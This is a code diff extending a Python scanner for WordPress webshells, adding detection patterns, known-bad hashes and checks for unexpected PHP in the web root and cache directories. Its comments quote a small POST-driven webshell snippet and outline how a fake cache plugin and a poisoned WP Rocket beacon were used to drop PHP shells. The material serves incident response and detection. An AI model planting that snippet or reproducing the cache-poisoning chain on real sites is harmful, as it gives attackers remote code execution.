@@ -37,7 +37,34 @@ PATTERNS = {
     "marker-post-decoder": re.compile(
         rb"\A\s*<!--[A-Za-z0-9]{6,}-->\s*<\?php[\s\S]{0,4096}\$_POST\s*\["
     ),
+    # aptennis 2026-12-18: `$a = $_POST; if (isset($a['k'])) { $f = $a['x']; $p = $a['y']; $f(...$p); }`
+    # injected at the top of active plugin files. No eval/base64, so other rules missed it.
+    "request-variadic-call": re.compile(
+        rb"\$\w+\s*=\s*\$_(?:POST|GET|REQUEST|COOKIE)\s*;[\s\S]{0,1200}?\$\w+\s*\(\s*\.\.\.\s*\$\w+\s*\)"
+    ),
+    # Loader that runs an image/text file as PHP, e.g. `include '/var/www/html/wp-content/5253c952.png';`
+    "media-include-loader": re.compile(
+        rb"<\?php[\s\S]{0,400}?\b(?:include|require)(?:_once)?\s*\(?\s*['\"][^'\"\n]+\.(?:png|jpe?g|gif|ico|bmp|webp|svg|txt)['\"]\s*\)?\s*;"
+    ),
+    # waterfall 2026-12-20: fake "Cache Enabler" 1.3.0 ("Site Tools") exposing a ce/v1 REST
+    # command channel. The genuine KeyCDN plugin registers no REST namespace.
+    "fake-cache-enabler-rest": re.compile(rb"['\"]ce/v1['\"]"),
+    # Same incident: WP Rocket performance-hints beacon poisoned with a URL containing
+    # `rel=stylesheet`, so lazy-background-CSS saved attacker PHP under wp-content/cache.
+    "poisoned-rocket-hint": re.compile(rb"https?:\\?/\\?/[^\"'\s]{1,200}\.php\?[^\"'\s]{0,80}rel=stylesheet"),
 }
+EXECUTABLE_SUFFIXES = {".php", ".phtml", ".php3", ".php4", ".php5", ".php7", ".phar"}
+# WordPress core web-root PHP plus the Docker image's config files. 2026-12-23 waterfall: a
+# `../` beacon hint made WP Rocket save a shell as /wpr-<hex>.php in the web root.
+CORE_ROOT_PHP = {"index.php", "wp-activate.php", "wp-blog-header.php", "wp-comments-post.php",
+                 "wp-config-sample.php", "wp-config.php", "wp-config-docker.php", "wp-cron.php",
+                 "wp-links-opml.php", "wp-load.php", "wp-login.php", "wp-mail.php", "wp-settings.php",
+                 "wp-signup.php", "wp-trackback.php", "xmlrpc.php"}
+# WP Rocket lazy-background-CSS writes `<saved file>.json` next to each file it fetched;
+# a sidecar for an executable name means it saved remote content as PHP.
+ROCKET_PHP_SIDECAR = re.compile(r"(?i)\.(php[0-9]*|phtml|phar)\.json$")
+# Generated-content trees that must never hold executable PHP.
+NO_EXEC_PREFIXES = ("wp-content/uploads/", "wp-content/cache/")
 TINY_EVAL_STUB = re.compile(rb"(?m)^(?![ \t]*(?://|#|\*|/\*))[^\n]*\beval\s*\(")
 TINY_STUB_BYTES = 600
 SMALL_LOADER_BYTES = 2048
@@ -79,6 +106,20 @@ KNOWN_WEBSHELL_HASHES = {
     "b465f2398b9869f2192a4c5bc5c1b7d07acbdddcf1fa7f75a7a0207f80bf9a27",
     "cae56c1b639224f38508c6f0d2c42b65662305a4a7d70a3e2671c6fc7849eb7e",
     "de9f07d38c15bf3ee4f226e70947e3da00bd229fbd894348d82e493fded23524",
+    # 2026-12-20 waterfall: fake Cache Enabler 1.3.0 plugin and WP Rocket cache drops.
+    "35e064c783708843f11da69e534c982e05b3ffce65989d79f76dc2e2f92a2d88",
+    "9c2847d659ca84fb0c58bb78e6b3aeafda992a10deeef0136036bbb9dcd35190",
+    "f7db4e7d616f9bea943cbbd6c8f81567586d5938e1d979bad8eeedb422d89264",
+    "0914a8562a509b24f4547347176e047e39545585315a933db019d728f1386f91",
+    "07d6c3c0b11bbd921b52ba1135753f9a796c5eba7ddc4f6d2498b97580900648",
+    "57f6776711eef0d87a3513aecb112be183a46674eb69824899c7a5566008d061",
+    "dfd1ba5138e56b175dc9b0bdca6318e6d58ff08eb2151156bdbf6a6b8c1c4585",
+    "0b1ac45d563b135beddc5d47b9cd2908eeeaf797735e26ee988d6b61ca4723fd",
+    "292bb2e5e301024b807b39eb728ce5e99a982f301cb340a80869d4fec4ec7d07",
+    # 2026-12-23 waterfall re-exploitation through the same WP Rocket chain.
+    "8b09b2e00b86cc1102d093b2c8721e6175e8bf05158f9c0104cd3a4269930e86",
+    "177b2e91bf1754b1da06b9e764c9bccf71897c9c957439c74fd18f673637d547",
+    "41584ac82e5ee35462bbb66a3ab83063bb7fb557595ece2acb460fee121cb509",
 }
 EMPTY_INDEX = re.compile(rb"\A\s*<\?php\s*// Silence is golden\.?\s*(?:\?>)?\s*\Z")
 NOT_FOUND_INDEX = (
@@ -97,6 +138,9 @@ def scan_tree(root):
     def walk_error(error):
         errors.append(str(error))
 
+    # Only judge web-root PHP for an actual WordPress root.
+    is_wordpress_root = (root / "wp-settings.php").is_file() or (root / "wp-load.php").is_file()
+
     for directory, dirs, files, dir_fd in os.fwalk(root, follow_symlinks=False, onerror=walk_error):
         for name in list(dirs):
             path = Path(directory) / name
@@ -110,6 +154,12 @@ def scan_tree(root):
             if path.is_symlink():
                 findings.append({"path": relative, "rule": "symlink-review", "line": None})
                 continue
+            if ROCKET_PHP_SIDECAR.search(name):
+                findings.append({"path": relative, "rule": "rocket-php-sidecar", "line": None})
+            if (is_wordpress_root and "/" not in relative
+                    and Path(name).suffix.lower() in EXECUTABLE_SUFFIXES
+                    and name not in CORE_ROOT_PHP):
+                findings.append({"path": relative, "rule": "unexpected-root-php", "line": None})
             known_text = path.suffix.lower() in TEXT_SUFFIXES or name in {".htaccess", ".user.ini"}
             try:
                 # Do not follow a symlink swapped in after the directory listing.
@@ -138,12 +188,12 @@ def scan_tree(root):
                     or EMPTY_INDEX.fullmatch(data.replace(b"\r\n", b"\n")) is not None
                     or data.replace(b"\r\n", b"\n").strip() == NOT_FOUND_INDEX
                 )
-                if relative.startswith("wp-content/uploads/") and not harmless_index and (
-                    not known_text or path.suffix.lower() in {
-                        ".php", ".phtml", ".php3", ".php4", ".php5", ".php7", ".phar"
-                    }
+                if relative.startswith(NO_EXEC_PREFIXES) and not harmless_index and (
+                    not known_text or path.suffix.lower() in EXECUTABLE_SUFFIXES
                 ):
-                    findings.append({"path": relative, "rule": "executable-upload-review",
+                    rule = ("executable-upload-review" if relative.startswith("wp-content/uploads/")
+                            else "executable-cache-review")
+                    findings.append({"path": relative, "rule": rule,
                                      "line": 1, "sha256": digest})
                 suffix = path.suffix.lower()
                 if suffix in MEDIA_SUFFIXES and re.search(rb"<\?php\b", data[:4096]):
